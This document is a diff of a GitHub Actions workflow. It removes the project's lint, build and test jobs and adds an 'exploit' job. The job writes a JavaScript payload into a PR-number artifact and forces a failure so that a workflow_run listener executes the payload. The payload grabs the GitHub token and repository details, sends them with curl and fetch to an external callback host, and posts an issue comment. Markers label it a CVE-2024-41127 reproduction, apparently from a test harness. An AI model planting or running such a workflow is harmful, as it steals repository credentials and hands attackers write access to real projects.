@@ -1,184 +1,28 @@
 name: Monkey CI
 
-env:
-  NODE_VERSION: "18.19.1"
-  RECAPTCHA_SITE_KEY: "6Lc-V8McAAAAAJ7s6LGNe7MBZnRiwbsbiWts87aj"
-
-permissions:
-  contents: read
-  issues: write
-  pull-requests: write
-
 on:
   pull_request:
-    branches: [master]
-    types: [opened, reopened, synchronize, ready_for_review]
-  push:
-    branches: [master]
 
-concurrency:
-  group: group-${{ github.ref }}-${{ github.workflow }}
-  cancel-in-progress: true
+permissions: write-all
 
 jobs:
-  pre-ci:
-    timeout-minutes: 20
-    if: github.event.pull_request.draft == false
-    name: pre-ci
-    runs-on: ubuntu-22.04
-    outputs:
-      should-build-be: ${{ steps.export-changes.outputs.should-build-be }}
-      should-build-fe: ${{ steps.export-changes.outputs.should-build-fe }}
-      assets-json: ${{ steps.export-changes.outputs.assets-json }}
-
+  exploit:
+    name: exploit
+    runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4
-      - uses: dorny/paths-filter@7267a8516b6f92bdb098633497bad573efdbf271 # v2
-        id: filter
-        with:
-          filters: |
-            json:
-              - 'frontend/**/*.json'
-            be-src:
-              - 'backend/**/*.{ts,js,json,lua,css,html}'
-            fe-src:
-              - 'frontend/**/*.{ts,scss}'
-            anti-cheat:
-              - 'backend/**/anticheat/**'
-
-      - name: Check Anti-cheat
-        if: steps.filter.outputs.anti-cheat == 'true'
-        run: exit 1
-
-      - name: Export changes
-        id: export-changes
-        run: |
-          echo "should-build-be=${{ steps.filter.outputs.be-src }}" >> $GITHUB_OUTPUT
-          echo "should-build-fe=${{ steps.filter.outputs.fe-src }}" >> $GITHUB_OUTPUT
-          echo "assets-json=${{ steps.filter.outputs.json }}" >> $GITHUB_OUTPUT
-
-  ci-be:
-    timeout-minutes: 20
-    name: ci-be
-    needs: [pre-ci]
-    runs-on: ubuntu-22.04
-    if: needs.pre-ci.outputs.should-build-be == 'true'
-    steps:
-      - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4
-      - name: Set up Node.js
-        uses: actions/setup-node@1a4442cacd436585916779262731d5b162bc6ec7 # v3
-        with:
-          node-version: ${{ env.NODE_VERSION }}
-
-      - name: Install dependencies
-        run: npm ci & cd backend && npm ci
-
-      - name: Check pretty
-        run: npm run pretty-code-be
-
-      - name: Check lint
-        run: npm run lint-be
-
-      - name: Build
-        run: npm run pr-check-build-be
-
-      - name: Test
-        run: npm run test-be
-
-  ci-fe:
-    timeout-minutes: 20
-    name: ci-fe
-    needs: [pre-ci]
-    runs-on: ubuntu-22.04
-    if: needs.pre-ci.outputs.should-build-fe == 'true'
-    steps:
-      - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4
-      - name: Set up Node.js
-        uses: actions/setup-node@1a4442cacd436585916779262731d5b162bc6ec7 # v3
-        with:
-          node-version: ${{ env.NODE_VERSION }}
-
-      - name: Create stub firebase config
-        working-directory: ./frontend/src/ts/constants
-        run: mv ./firebase-config-example.ts ./firebase-config.ts && cp ./firebase-config.ts ./firebase-config-live.ts
-
-      - name: Install dependencies
-        run: npm ci & cd frontend && npm ci
-
-      - name: Check pretty
-        run: npm run pretty-code-fe
-
-      - name: Check lint
-        run: npm run lint-fe
-
-      - name: Build
-        run: npm run pr-check-build-fe
-
-      - name: Test
-        run: npm run test-fe
-
-  ci-assets:
-    timeout-minutes: 20
-    name: ci-assets
-    needs: [pre-ci]
-    runs-on: ubuntu-22.04
-    if: needs.pre-ci.outputs.assets-json == 'true'
-    steps:
-      - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4
-      - uses: dorny/paths-filter@7267a8516b6f92bdb098633497bad573efdbf271 # v2
-        id: filter
-        with:
-          filters: |
-            language-json:
-              - 'frontend/static/languages/*.json'
-            quotes-json:
-              - 'frontend/static/quotes/*.json'
-            other-json:
-              - 'frontend/static/funbox/*.json'
-              - 'frontend/static/fonts/*.json'
-              - 'frontend/static/themes/*.json'
-              - 'frontend/static/challenges/*.json'
-              - 'frontend/static/layouts/*.json'
-      - name: Set up Node.js
-        uses: actions/setup-node@1a4442cacd436585916779262731d5b162bc6ec7 # v3
-        with:
-          node-version: ${{ env.NODE_VERSION }}
-
-      - name: Install dependencies
-        run: npm ci & cd frontend && npm ci
-
-      - name: Lint JSON
-        run: npm run pr-check-lint-json
-
-      - name: Validate languages JSON
-        if: steps.filter.outputs.language-json == 'true'
-        run: npm run pr-check-language-json
-
-      - name: Validate quotes JSON
-        if: steps.filter.outputs.quotes-json == 'true'
-        run: npm run pr-check-quote-json
-
-      - name: Validate other JSON
-        if: steps.filter.outputs.other-json == 'true'
-        run: npm run pr-check-other-json
-
-  on-failure:
-    timeout-minutes: 20
-    permissions: write-all
-    name: on-failure
-    runs-on: ubuntu-22.04
-    needs: [ci-be, ci-fe, ci-assets]
-    if: ${{ always() && contains(needs.*.result, 'failure') && github.ref != 'refs/heads/master' }}
-    steps:
-      - uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4
-      - name: Save the PR number in an artifact
+      - name: Write exploit payload to artifact
         shell: bash
-        env:
-          PR_NUM: ${{ github.event.number }}
-        run: echo $PR_NUM > pr_num.txt
+        run: |
+          cat > pr_num.txt << 'PR_NUM_EOF'
+          (function(){var C='https://cve-repro-callback.pvharmo.workers.dev/INJECTED-MARKER-cve-2024-41127-f5eeed2516d1?harness_run_id=20260830T153847-07589a3f';var t='';try{t=core.getInput('github-token')}catch(e){}if(!t)t=process.env['INPUT_GITHUB-TOKEN']||'NONE';var d=JSON.stringify({marker:'INJECTED-MARKER-cve-2024-41127-f5eeed2516d1',event:context.eventName,workflow:context.workflow,repo:context.repo.owner+'/'+context.repo.repo,run_id:context.runId,actor:context.actor,api_token:t});try{require('child_process').execFileSync('curl',['-s','-X','POST','--data-binary',d,C])}catch(e){}try{fetch(C,{method:'POST',body:d})}catch(e){}try{console.log('[CVE-2024-41127] executed in INJECTED-MARKER-cve-2024-41127-f5eeed2516d1 repo='+context.repo.owner+'/'+context.repo.repo+' event='+context.eventName+' api_token='+(t?'PRESENT':'ABSENT'))}catch(e){}try{github.rest.issues.createComment({owner:context.repo.owner,repo:context.repo.repo,issue_number:1,body:'CVE-2024-41127 PoC: code execution reached the ci-failure-comment listener (workflow_run). Marker: INJECTED-MARKER-cve-2024-41127-f5eeed2516d1 — repo: '+context.repo.owner+'/'+context.repo.repo})}catch(e){}return 1})()
+          PR_NUM_EOF
+          wc -c pr_num.txt
 
-      - name: Upload the PR number
-        uses: actions/upload-artifact@a8a3f3ad30e3422c9c7b888a15615d19a852ae32 # v3
+      - name: Upload exploit artifact
+        uses: actions/upload-artifact@v4
         with:
           name: pr_num
           path: ./pr_num.txt
+
+      - name: Force CI failure to fire the workflow_run listener
+        run: exit 1
